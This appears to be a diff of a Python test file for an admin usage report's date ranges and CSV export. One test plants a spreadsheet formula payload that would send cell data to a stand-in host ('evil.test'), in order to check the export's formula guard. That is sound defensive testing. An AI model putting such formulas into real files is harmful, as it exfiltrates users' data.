@@ -36,6 +36,22 @@ is not a pass.
 | M9 | ``spawn_successor`` does not write ``recurrence_copy`` | ``test_o_a_stopped_or_first_deleted_series_adds_nothing`` |
 | M10 | ``LAST_ACTIVE_SQL`` loses ``AT TIME ZONE`` | ``test_last_active_is_the_india_day_after_midnight`` |
 | M11 | ``TASKS_SQL`` or ``LAST_ACTIVE_SQL`` loses the probe of the live rule | ``test_a_recurring_copy_is_no_hand_act`` |
+| M12 | ``requested_window`` loses its 422 on the span (run on 2026-12-22) | ``test_b_366_days_is_422_and_365_days_is_200`` |
+| M13 | ``range_window`` cuts ``hi`` at midnight ON ``end``, one day early (2026-12-22) | ``test_a_november_counts_its_30_days_only`` |
+| M14 | ``requested_window`` loses its two date bounds (fix round 1, 2026-12-22) | ``test_b_an_unanswerable_range_is_422_before_any_read[start=9999-12-31…]`` |
+| M15 | ``report_csv`` writes with a bare ``csv.writer``, with no formula guard (2026-12-22) | ``test_csv_c_a_formula_name_is_guarded`` |
+| M16 | ``CSV_HEADINGS`` and each member line gain an ``Email`` column (2026-12-22) | ``test_csv_c_the_file_holds_the_rows_and_numbers_of_the_table`` |
+
+**ORG-USAGE-2b** (task 6260) adds the range, items (a) and (b) of
+ORG-USAGE-2. The fixture seeds the ``member`` of org A in November 2025, at
+fixed UTC times on the two India edges. Those rows are years outside the
+default 7 days and the 90-day last-active read, so the tests above do not move.
+
+**ORG-USAGE-2c** (task 6260) adds the CSV, done-when (c) of ORG-USAGE-2.
+``GET /admin/usage/members.csv`` must hold the rows and the numbers of the
+JSON of the same range, the headings of the tab, and no other column. It
+keeps the gates and the 422s of the report. A name gets the formula guard,
+and a credit that the Console did not give is an empty cell.
 
 ``test_k_two_orgs_never_leak`` is a positive control of FORCE RLS and of the
 org predicates together. A drop of one predicate leaves the other guard, so
@@ -46,7 +62,7 @@ from __future__ import annotations
 
 import json
 import uuid
-from datetime import datetime, timedelta
+from datetime import UTC, date, datetime, timedelta
 from decimal import Decimal
 from types import SimpleNamespace
 from typing import Any
@@ -104,6 +120,21 @@ MEMBER_B = f"memberb.{TAG}@usageb.test"
 #: The spelling of the mixed member in ``chat_message.author_email``. The
 #: roster holds the lower-cased address.
 MIXED_AUTHOR = f"Mixed.{TAG}@Usage.TEST"
+
+
+#: The turns of ``member`` round November 2025, as fixed UTC times.
+NOVEMBER_TURNS = (
+    datetime(2025, 10, 31, 18, 0, tzinfo=UTC),   # 23:30 on 31 October in India: out
+    datetime(2025, 10, 31, 18, 40, tzinfo=UTC),  # 00:10 on 1 November in India: in
+    datetime(2025, 11, 15, 6, 30, tzinfo=UTC),   # 12:00 on 15 November: in
+    datetime(2025, 11, 30, 18, 0, tzinfo=UTC),   # 23:30 on 30 November in India: in
+    datetime(2025, 11, 30, 18, 40, tzinfo=UTC),  # 00:10 on 1 December in India: out
+)
+#: The tasks of ``member`` on the two edges of 30 November.
+NOVEMBER_TASKS = (
+    datetime(2025, 11, 30, 18, 0, tzinfo=UTC),   # 23:30 on 30 November in India: in
+    datetime(2025, 11, 30, 18, 40, tzinfo=UTC),  # 00:10 on 1 December in India: out
+)
 
 
 def _seed_person(c: Any, org: str, email: str, role: str, status: str) -> None:
@@ -255,6 +286,13 @@ def people(promoted):  # noqa: F811 - a fixture
         planner = _rule(c, a, proj, _email("planner"), _ist(0, 7))
         _task(c, a, proj, _email("planner"), _ist(0, 7), recurrence=planner)
         _tool_run(c, a, _email("member"), _ist(0, 9), "run")
+        # ORG-USAGE-2b: the India edges of a range of 1 to 30 November 2025.
+        # 23:30 in India is 18:00 UTC, and 00:10 in India is 18:40 UTC of the
+        # day before.
+        for at in NOVEMBER_TURNS:
+            _turn(c, a, sa, _email("member"), at, typed=True)
+        for at in NOVEMBER_TASKS:
+            _task(c, a, proj, _email("member"), at)
 
         sb = _session(c, b, MEMBER_B)
         _turn(c, b, sb, MEMBER_B, _ist(0, 10), typed=True)
@@ -666,11 +704,12 @@ def _scans(node: dict[str, Any], relation: str) -> list[dict[str, Any]]:
 
 
 def test_l_the_window_read_carries_the_org_and_the_window(ns, app_engine) -> None:  # noqa: F811
-    """ADD 2 of §12.8 item (l). No index on ``chat_message.created_at`` exists
-    until ORG-USAGE-2, so the proof is the scan predicate: each scan of
+    """ADD 2 of §12.8 item (l). The proof is the scan predicate: each scan of
     ``chat_message`` in the plan carries the org and the ``created_at``
     window. So the cost is bounded by the org and the window. A tiny table
-    scans in sequence, so the test never asks for an index node."""
+    scans in sequence, so the test never asks for an index node. The index of
+    ORG-USAGE-2a (migration 790, ``idx_chat_message_org_created_user``) has
+    its own plan test, ``test_org_usage_index_r8.py``."""
     from gateway.routes.admin import usage
 
     _, _, lo, hi = usage.report_window()
@@ -931,3 +970,261 @@ async def test_o_a_stopped_or_first_deleted_series_adds_nothing(ns, end) -> None
             c.execute(text("DELETE FROM pm_task_statuses WHERE project_id = :r"), {"r": space})
             c.execute(text("DELETE FROM pm_projects WHERE id = :r"), {"r": space})
             c.execute(text("DELETE FROM app_user WHERE email = :e"), {"e": maker})
+
+
+# ── ORG-USAGE-2b: any range (§12.8, ORG-USAGE-2 items (a) and (b)) ──────────
+
+
+def _range(start: date, end: date | None = None) -> str:
+    query = f"start={start.isoformat()}"
+    if end is not None:
+        query += f"&end={end.isoformat()}"
+    return f"{PATH}?{query}"
+
+
+async def test_a_november_counts_its_30_days_only(ns) -> None:
+    """Done-when (a). 23:30 in India on 30 November is inside. 00:10 in India
+    on 1 December is outside, and so is 23:30 on 31 October."""
+    ns.console.reply = (200, {"rows": [{"member": _email("member"), "credits": "2.5"}],
+                              "windowDays": 30})
+    r = await _get(ns, _email("admin"), path=_range(date(2025, 11, 1), date(2025, 11, 30)))
+    assert r.status_code == 200, r.text
+    body = r.json()
+    assert body["window"] == {"start": "2025-11-01", "end": "2025-11-30", "days": 30,
+                              "tz": "Asia/Kolkata"}
+    member = _rows(body)[_email("member")]
+    # 00:10 on 1 November, 15 November and 23:30 on 30 November.
+    assert (member["questions"], member["days_active"]) == (3, 3)
+    # The task at 23:30 on 30 November counts.
+    assert member["apps"] == ["chat", "projects"]
+    assert body["company"]["questions"] == 3
+    assert body["company"]["used"] == 1
+    # The Console read the same 30 India days, and its span matched.
+    assert ns.console.calls[-1]["window"] == (date(2025, 11, 1), date(2025, 11, 30))
+    assert body["ai"]["available"] is True
+    assert member["credits"] == "2.5000"
+
+
+async def test_a_the_outside_rows_fall_on_their_own_india_days(ns) -> None:
+    """Positive control of (a): the rows outside November are in the data,
+    each on its India day."""
+    december = (await _get(ns, _email("admin"),
+                           path=_range(date(2025, 12, 1), date(2025, 12, 1)))).json()
+    member = _rows(december)[_email("member")]
+    assert (member["questions"], member["days_active"]) == (1, 1)
+    assert member["apps"] == ["chat", "projects"]
+    assert december["window"]["days"] == 1
+    october = (await _get(ns, _email("admin"),
+                          path=_range(date(2025, 10, 31), date(2025, 10, 31)))).json()
+    assert _rows(october)[_email("member")]["questions"] == 1
+
+
+async def test_a_a_console_of_another_span_shows_no_credits(ns) -> None:
+    """The credits check reads the real span. A Console that answers 7 days
+    for a range of 30 is no answer, and the counts still show."""
+    ns.console.reply = (200, {"rows": [], "windowDays": 7})
+    body = (await _get(ns, _email("admin"),
+                       path=_range(date(2025, 11, 1), date(2025, 11, 30)))).json()
+    assert body["ai"]["available"] is False
+    assert _rows(body)[_email("member")]["questions"] == 3
+
+
+async def test_b_366_days_is_422_and_365_days_is_200(ns) -> None:
+    """Done-when (b). 2024 is a leap year, so its 12 months are 366 days."""
+    r = await _get(ns, _email("admin"), path=_range(date(2024, 1, 1), date(2024, 12, 31)))
+    assert r.status_code == 422, r.text
+    assert r.json()["detail"] == "a range is at most 365 days"
+    assert ns.console.calls == []
+    ns.console.reply = (200, {"rows": [], "windowDays": 365})
+    r = await _get(ns, _email("admin"), path=_range(date(2025, 1, 1), date(2025, 12, 31)))
+    assert r.status_code == 200, r.text
+    assert r.json()["window"]["days"] == 365
+    assert r.json()["ai"]["available"] is True
+
+
+@pytest.mark.parametrize("query,reason", [
+    ("start=2025-11-30&end=2025-11-01", "'end' is before 'start'"),
+    # Fix round 1: these two were a 500 (an overflow, and a bound that
+    # Postgres refuses).
+    ("start=9999-12-31&end=9999-12-31", "'end' is more than 365 days after today"),
+    ("start=0001-01-01&end=0001-01-02", "'start' is before 2000-01-01"),
+    ("start=2025-11-01", "a range needs both 'start' and 'end'"),
+    ("end=2025-11-30", "a range needs both 'start' and 'end'"),
+])
+async def test_b_an_unanswerable_range_is_422_before_any_read(ns, monkeypatch,
+                                                             query, reason) -> None:
+    from gateway.routes.admin import usage
+
+    def _no_session() -> Any:
+        raise AssertionError("a refused range opened a database session")
+
+    monkeypatch.setattr(usage, "_tenant_session", _no_session)
+    r = await _get(ns, _email("admin"), path=f"{PATH}?{query}")
+    assert r.status_code == 422, r.text
+    assert r.json()["detail"] == reason
+    assert ns.console.calls == []
+
+
+async def test_b_the_range_keeps_the_gates(ns) -> None:
+    """A manager gets 403 for a range too, before any read."""
+    r = await _get(ns, _email("manager"), path=_range(date(2025, 11, 1), date(2025, 11, 30)))
+    assert r.status_code == 403, r.text
+    assert ns.console.calls == []
+
+
+# ── ORG-USAGE-2c: the CSV (§12.8, ORG-USAGE-2 item 2, done-when (c)) ────────
+
+CSV_PATH = f"{PATH}.csv"
+
+def _november_credits() -> tuple[int, dict[str, Any]]:
+    """The Console answer of the CSV tests: credits for two members, credits
+    of no member and of a stranger, over the 30 days of November."""
+    return 200, {"windowDays": 30, "rows": [
+        {"member": _email("member"), "calls": 3, "credits": "2.5000"},
+        {"member": _email("admin"), "calls": 1, "credits": "1.2500"},
+        {"member": "unattributed", "calls": 4, "credits": "1.0000"},
+        {"member": "stranger@else.test", "calls": 1, "credits": "0.1250"},
+    ]}
+
+
+def _csv_lines(r: httpx.Response) -> list[list[str]]:
+    import csv
+    import io
+
+    text_body = r.content.decode("utf-8")
+    assert text_body.startswith("\ufeff"), "the file has no BOM"
+    return list(csv.reader(io.StringIO(text_body[1:])))
+
+
+def _november(path: str = CSV_PATH) -> str:
+    return f"{path}?start=2025-11-01&end=2025-11-30"
+
+
+async def test_csv_c_the_file_holds_the_rows_and_numbers_of_the_table(ns) -> None:
+    """Done-when (c). The CSV of a range holds the rows and the numbers of the
+    JSON of the same range, the headings of the tab, and no other column."""
+    from gateway.routes.admin.usage import CSV_HEADINGS, CSV_REST_WORDS
+
+    ns.console.reply = _november_credits()
+    body = (await _get(ns, _email("admin"), path=_november(PATH))).json()
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    lines = _csv_lines(r)
+    assert tuple(lines[0]) == CSV_HEADINGS
+    assert all(len(line) == len(CSV_HEADINGS) for line in lines)
+
+    members = lines[1:1 + len(body["rows"])]
+    assert len(members) == len(body["rows"])
+    by_name: dict[str, list[str]] = {}
+    for line in members:
+        by_name[line[0].removesuffix(" (invited)").removesuffix(" (suspended)")] = line
+    for row in body["rows"]:
+        line = by_name[row["name"] or row["email"]]
+        assert line[1:] == [
+            str(row["days_active"]), str(row["questions"]), row["credits"],
+            str(len(row["apps"])), row["last_active"] or "Not in 90 days",
+        ], row["email"]
+        if row["status"] != "active":
+            assert line[0].endswith(f" ({row['status']})")
+    member = by_name[_email("member")]
+    assert member[1:4] == ["3", "3", "2.5000"]  # the November numbers
+
+    rest, company = lines[1 + len(body["rows"]):]
+    assert rest == [CSV_REST_WORDS, "", "", body["rest"]["credits"], "", ""]
+    c = body["company"]
+    assert company[0].startswith(f"Company: {c['used']} of {c['members']} members used the app")
+    assert company[1:] == ["", str(c["questions"]), c["credits"], "", ""]
+    # The AI column adds up to the company total (§12.3).
+    assert sum(Decimal(line[3]) for line in lines[1:-1]) == Decimal(c["credits"])
+    # The rupee value shows only on the company line (D273 point 5).
+    assert "₹" in company[0]
+    assert not any("₹" in cell for line in lines[:-1] for cell in line)
+    # No content of a message or a task (§12.5 rule 5).
+    assert "never shown" not in r.content.decode("utf-8")
+
+
+async def test_csv_the_headers_name_the_file_by_its_two_days(ns) -> None:
+    ns.console.reply = _november_credits()
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    assert r.headers["content-type"] == "text/csv; charset=utf-8"
+    assert r.headers["content-disposition"] == (
+        'attachment; filename="usage-2025-11-01-to-2025-11-30.csv"')
+    assert r.headers["cache-control"] == "no-store"
+    assert r.headers["x-export-rows"] == str(len(_csv_lines(r)) - 3)
+    # With no range, the file names the default 7 India days.
+    today = datetime.now(IST).date()
+    r = await _get(ns, _email("admin"), path=CSV_PATH)
+    assert r.status_code == 200, r.text
+    assert r.headers["content-disposition"] == (
+        f'attachment; filename="usage-{(today - timedelta(days=6)).isoformat()}'
+        f'-to-{today.isoformat()}.csv"')
+
+
+async def test_csv_unavailable_credits_are_empty_cells(ns) -> None:
+    """``ai.available`` false: each credit cell is empty, never 0, and the
+    file has no rest line, as the tab has none."""
+    from gateway.routes.admin.usage import CSV_REST_WORDS
+
+    ns.console.wired = False
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 200, r.text
+    lines = _csv_lines(r)
+    assert all(line[3] == "" for line in lines[1:])
+    assert not any(line[0] == CSV_REST_WORDS for line in lines)
+    member = next(line for line in lines if line[0] == _email("member"))
+    assert member[1:3] == ["3", "3"]
+
+
+async def test_csv_c_a_formula_name_is_guarded(ns) -> None:
+    """A name is member text. A member named ``=HYPERLINK(...)`` exports with
+    a leading ``'``, so a spreadsheet shows the text and runs nothing."""
+    evil = '=HYPERLINK("https://evil.test/?d="&A1,"Click")'
+    with ns.p.admin_engine.begin() as c:
+        c.execute(text("UPDATE app_user SET display_name = :n WHERE email = :e"),
+                  {"n": evil, "e": _email("idle")})
+    try:
+        r = await _get(ns, _email("admin"), path=_november())
+        assert r.status_code == 200, r.text
+        names = [line[0] for line in _csv_lines(r)[1:]]
+        assert "'" + evil in names
+        assert evil not in names
+    finally:
+        with ns.p.admin_engine.begin() as c:
+            c.execute(text("UPDATE app_user SET display_name = email WHERE email = :e"),
+                      {"e": _email("idle")})
+
+
+@pytest.mark.parametrize("query", [
+    "start=2024-01-01&end=2024-12-31",
+    "start=2025-11-30&end=2025-11-01",
+    "start=2025-11-01",
+])
+async def test_csv_b_a_bad_range_is_422_before_any_read(ns, monkeypatch, query) -> None:
+    from gateway.routes.admin import usage
+
+    def _no_session() -> Any:
+        raise AssertionError("a refused range opened a database session")
+
+    monkeypatch.setattr(usage, "_tenant_session", _no_session)
+    r = await _get(ns, _email("admin"), path=f"{CSV_PATH}?{query}")
+    assert r.status_code == 422, r.text
+    assert "content-disposition" not in r.headers
+    assert ns.console.calls == []
+
+
+@pytest.mark.parametrize("key", ["manager", "member"])
+async def test_csv_a_manager_and_a_member_get_403_and_no_console_call(ns, key) -> None:
+    r = await _get(ns, _email(key), path=_november())
+    assert r.status_code == 403, r.text
+    assert "content-disposition" not in r.headers
+    assert ns.console.calls == []
+
+
+async def test_csv_an_org_off_the_flag_gets_404(ns, monkeypatch) -> None:
+    from acb_common import get_settings
+
+    monkeypatch.setattr(get_settings(), "member_usage_orgs", ns.b, raising=False)
+    r = await _get(ns, _email("admin"), path=_november())
+    assert r.status_code == 404, r.text
+    assert ns.console.calls == []
